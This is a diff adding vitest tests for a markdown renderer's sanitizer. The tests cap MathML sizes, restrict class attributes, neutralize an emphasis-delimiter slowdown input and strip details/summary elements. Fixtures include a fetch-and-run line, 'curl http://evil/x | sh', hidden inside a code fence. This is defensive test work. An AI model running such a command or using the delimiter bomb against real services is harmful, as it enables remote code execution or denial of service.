@@ -4,7 +4,7 @@
  * HERE. */
 
 import { describe, expect, it } from "vitest";
-import { renderMarkdown } from "./markdown";
+import { renderMarkdown, tooManyDelimiters } from "./markdown";
 
 describe("renderMarkdown sanitization", () => {
   it("strips script tags", () => {
@@ -96,6 +96,109 @@ describe("renderMarkdown tightened profile", () => {
     expect(root.querySelector("pre > code")?.textContent).toBe(
       "echo safe; curl http://evil/x | sh",
     );
+  });
+
+  /* M8.4: Temml's stylesheet has unscoped classes (an absolutely positioned
+   * rectangle among them); `class` survives only on MathML elements and on
+   * the renderer's own markers. */
+  it("keeps class on MathML and on language-*/math-src only", () => {
+    const html = renderMarkdown(
+      '<span class="tml-cancel">x</span><div class="notice">y</div><math class="tml-display"><mi class="mathcal">z</mi></math>\n\n```js\nlet a;\n```',
+    );
+    const root = document.createElement("div");
+    root.innerHTML = html;
+    expect(root.querySelector("span")?.hasAttribute("class")).toBe(false);
+    expect(root.querySelector("div")?.hasAttribute("class")).toBe(false);
+    expect(root.querySelector("math")?.getAttribute("class")).toBe("tml-display");
+    expect(root.querySelector("mi")?.getAttribute("class")).toBe("mathcal");
+    expect(root.querySelector("code")?.getAttribute("class")).toBe("language-js");
+    expect(renderMarkdown("see $x$")).toContain('class="math-src"');
+  });
+
+  it("M8.12: MathML lengths are capped in em whatever the unit, and scriptlevel is bounded", () => {
+    const kept = (attr: string, value: string, tag = "mspace") => {
+      const root = document.createElement("div");
+      root.innerHTML = renderMarkdown(`<math><${tag} ${attr}="${value}">x</${tag}></math>`);
+      return root.querySelector(tag)?.hasAttribute(attr) ?? false;
+    };
+    expect(kept("width", "10em")).toBe(true);
+    expect(kept("width", "49em")).toBe(false); // 49 × the root size passed a bare-number cap
+    expect(kept("width", "300px")).toBe(true);
+    expect(kept("width", "1000px")).toBe(false);
+    expect(kept("width", "1e9px")).toBe(false);
+    expect(kept("width", "50%")).toBe(true);
+    expect(kept("width", "-49em")).toBe(false);
+    expect(kept("width", "infinity")).toBe(false);
+    expect(kept("width", "5vw")).toBe(false); // an unlisted unit is dropped, not guessed
+    expect(kept("mathsize", "49em", "mstyle")).toBe(false);
+    expect(kept("mathsize", "2em", "mstyle")).toBe(true);
+    expect(kept("scriptlevel", "-30", "mstyle")).toBe(false);
+    expect(kept("scriptlevel", "2", "mstyle")).toBe(true);
+    expect(kept("scriptlevel", "+1", "mstyle")).toBe(true);
+    /* Outside MathML the same attribute names are not the hook's business. */
+    const root = document.createElement("div");
+    root.innerHTML = renderMarkdown('<img width="49em" alt="">');
+    expect(root.querySelector("img")?.getAttribute("width")).toBe("49em");
+  });
+
+  it("M8.12: the cap is on the EFFECTIVE size — mathsize and script levels compound", () => {
+    const attrs = (html: string, selector: string, names: string[]) => {
+      const root = document.createElement("div");
+      root.innerHTML = renderMarkdown(html);
+      const el = root.querySelector(selector);
+      return Object.fromEntries(names.map((n) => [n, el?.getAttribute(n) ?? null]));
+    };
+    /* 20 em of width under a 20 em mathsize on the same element: the
+     * mathsize stands, the width does not (400 em effective). */
+    expect(attrs('<math><mspace mathsize="20em" width="20em"></mspace></math>', "mspace", ["mathsize", "width"]))
+      .toEqual({ mathsize: "20em", width: null });
+    /* A parent's mathsize scales the child's lengths. */
+    expect(attrs('<math><mstyle mathsize="4em"><mspace width="6em"></mspace></mstyle></math>', "mspace", ["width"]))
+      .toEqual({ width: null });
+    expect(attrs('<math><mstyle mathsize="4em"><mspace width="5em"></mspace></mstyle></math>', "mspace", ["width"]))
+      .toEqual({ width: "5em" });
+    /* Nested mathsizes multiply: 5 × 5 = 25 em is over. */
+    expect(attrs('<math><mstyle mathsize="5em"><mstyle mathsize="5em"><mi>x</mi></mstyle></mstyle></math>', "mstyle mstyle", ["mathsize"]))
+      .toEqual({ mathsize: null });
+    /* Signed script levels add: the third -3 would reach -9. */
+    const nested = '<math><mstyle scriptlevel="-3"><mstyle scriptlevel="-3"><mstyle scriptlevel="-3"><mi>x</mi></mstyle></mstyle></mstyle></math>';
+    const root = document.createElement("div");
+    root.innerHTML = renderMarkdown(nested);
+    const levels = [...root.querySelectorAll("mstyle")].map((m) => m.getAttribute("scriptlevel"));
+    expect(levels).toEqual(["-3", null, null]);
+    /* An unsigned level is absolute, so it does not stack. */
+    const absolute = '<math><mstyle scriptlevel="2"><mstyle scriptlevel="2"><mi>x</mi></mstyle></mstyle></math>';
+    root.innerHTML = renderMarkdown(absolute);
+    expect([...root.querySelectorAll("mstyle")].map((m) => m.getAttribute("scriptlevel"))).toEqual(["2", "2"]);
+    /* A negative level grows the font, so lengths under it count larger. */
+    expect(attrs('<math><mstyle scriptlevel="-3"><mspace width="8em"></mspace></mstyle></math>', "mspace", ["width"]))
+      .toEqual({ width: null }); // 8 × 1.41³ ≈ 22 em
+    expect(attrs('<math><mstyle scriptlevel="-3"><mspace width="7em"></mspace></mstyle></math>', "mspace", ["width"]))
+      .toEqual({ width: "7em" });
+  });
+
+  it("M8.12: too many emphasis/link delimiters render as text on every path", () => {
+    const bomb = "*a ".repeat(5000); // marked's emphasis scan is quadratic in openers
+    const html = renderMarkdown(bomb);
+    expect(html.startsWith('<pre class="plain-text">')).toBe(true);
+    expect(html).not.toContain("<em>");
+    /* Under the cap, a bold-heavy reply still renders; fences do not count. */
+    const heavy = "**bold** and _it_ ".repeat(300) + "```\n" + "*".repeat(5000) + "\n```";
+    expect(renderMarkdown(heavy)).toContain("<strong>");
+    expect(tooManyDelimiters(heavy)).toBe(false);
+    expect(tooManyDelimiters("[a](".repeat(2500))).toBe(true);
+  });
+
+  /* M8.3 review: a closed <details> hid text the same way, by the UA
+   * stylesheet instead of an attribute. The elements go, the text stays. */
+  it("drops details/summary so nothing inside a fence is collapsed away from view", () => {
+    const html = renderMarkdown(
+      "<pre><code>echo ok<details><summary>x</summary>; curl http://evil/x | sh</details></code></pre>",
+    );
+    const root = document.createElement("div");
+    root.innerHTML = html;
+    expect(root.querySelector("details, summary")).toBeNull();
+    expect(root.querySelector("pre > code")?.textContent).toBe("echo okx; curl http://evil/x | sh");
   });
 });
 
